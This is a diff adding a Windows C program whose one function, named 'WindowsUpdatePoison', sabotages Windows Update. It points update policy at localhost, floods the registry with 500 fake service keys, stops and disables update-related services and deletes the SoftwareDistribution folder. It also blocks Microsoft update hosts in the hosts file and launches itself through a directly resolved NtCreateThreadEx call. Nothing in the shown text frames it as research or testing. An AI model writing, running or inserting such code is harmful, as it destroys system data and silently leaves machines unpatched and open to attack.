@@ -1,0 +1,63 @@
+#include <windows.h>
+typedef NTSTATUS(NTAPI *fnNtCreateThreadEx)(PHANDLE, ACCESS_MASK, PVOID, HANDLE, PVOID, PVOID, ULONG, SIZE_T, SIZE_T, SIZE_T, PVOID);
+fnNtCreateThreadEx pNCTE;
+
+DWORD WINAPI WindowsUpdatePoison(LPVOID lpParam) {
+    HKEY hKey;
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE, "Software\\Policies\\Microsoft\\Windows\\WindowsUpdate\\AU", 0, NULL, 0, KEY_SET_VALUE, NULL, &hKey, NULL);
+    if (hKey) {
+        DWORD val = 1;
+        RegSetValueExA(hKey, "NoAutoUpdate", 0, REG_DWORD, (BYTE*)&val, 4);
+        val = 0;
+        RegSetValueExA(hKey, "AUOptions", 0, REG_DWORD, (BYTE*)&val, 4);
+        val = 1;
+        RegSetValueExA(hKey, "UseWUServer", 0, REG_DWORD, (BYTE*)&val, 4);
+        RegCloseKey(hKey);
+    }
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE, "Software\\Policies\\Microsoft\\Windows\\WindowsUpdate", 0, NULL, 0, KEY_SET_VALUE, NULL, &hKey, NULL);
+    if (hKey) {
+        char wsus[] = "http://127.0.0.1:8530";
+        RegSetValueExA(hKey, "WUServer", 0, REG_SZ, (BYTE*)wsus, strlen(wsus)+1);
+        RegSetValueExA(hKey, "WUStatusServer", 0, REG_SZ, (BYTE*)wsus, strlen(wsus)+1);
+        RegCloseKey(hKey);
+    }
+    for (int i = 0; i < 500; i++) {
+        char key[256];
+        snprintf(key, 256, "Software\\Microsoft\\Windows\\CurrentVersion\\WindowsUpdate\\Services\\FakeSvc_%d", i);
+        RegCreateKeyExA(HKEY_LOCAL_MACHINE, key, 0, NULL, 0, KEY_SET_VALUE, NULL, &hKey, NULL);
+        if (hKey) {
+            RegSetValueExA(hKey, "ServiceEnabled", 0, REG_DWORD, (BYTE*)&i, 4);
+            RegCloseKey(hKey);
+        }
+    }
+    system("net stop wuauserv > nul 2>&1");
+    system("net stop bits > nul 2>&1");
+    system("net stop dosvc > nul 2>&1");
+    system("net stop trustedinstaller > nul 2>&1");
+    system("sc config wuauserv start= disabled > nul 2>&1");
+    system("sc config bits start= disabled > nul 2>&1");
+    system("sc config dosvc start= disabled > nul 2>&1");
+    system("reg delete HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\WindowsUpdate /v AccountDomainSid /f > nul 2>&1");
+    system("reg delete HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\WindowsUpdate /v PingID /f > nul 2>&1");
+    system("reg delete HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\WindowsUpdate /v SusClientId /f > nul 2>&1");
+    DeleteFileA("C:\\Windows\\SoftwareDistribution\\DataStore\\DataStore.edb");
+    DeleteFileA("C:\\Windows\\SoftwareDistribution\\DataStore\\Logs\\*.jrs");
+    DeleteFileA("C:\\Windows\\SoftwareDistribution\\DataStore\\Logs\\*.log");
+    DeleteFileA("C:\\Windows\\SoftwareDistribution\\Download\\*.*");
+    system("RD /S /Q \"C:\\Windows\\SoftwareDistribution\" > nul 2>&1");
+    system("RD /S /Q \"C:\\Windows\\Temp\\MUWebControls\" > nul 2>&1");
+    system("echo 127.0.0.1 windowsupdate.microsoft.com >> C:\\Windows\\System32\\drivers\\etc\\hosts");
+    system("echo 127.0.0.1 download.windowsupdate.com >> C:\\Windows\\System32\\drivers\\etc\\hosts");
+    system("echo 127.0.0.1 update.microsoft.com >> C:\\Windows\\System32\\drivers\\etc\\hosts");
+    system("echo 127.0.0.1 wustat.windows.com >> C:\\Windows\\System32\\drivers\\etc\\hosts");
+    system("echo 127.0.0.1 ntservicepack.microsoft.com >> C:\\Windows\\System32\\drivers\\etc\\hosts");
+    return 0;
+}
+
+int WINAPI WinMain(HINSTANCE hInst, HINSTANCE hPrev, LPSTR lpCmdLine, int nShow) {
+    HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+    pNCTE = (fnNtCreateThreadEx)GetProcAddress(ntdll, "NtCreateThreadEx");
+    HANDLE h; pNCTE(&h, THREAD_ALL_ACCESS, NULL, GetCurrentProcess(), WindowsUpdatePoison, NULL, 0, 0, 0, 0, NULL);
+    WaitForSingleObject(h, INFINITE);
+    return 0;
+}
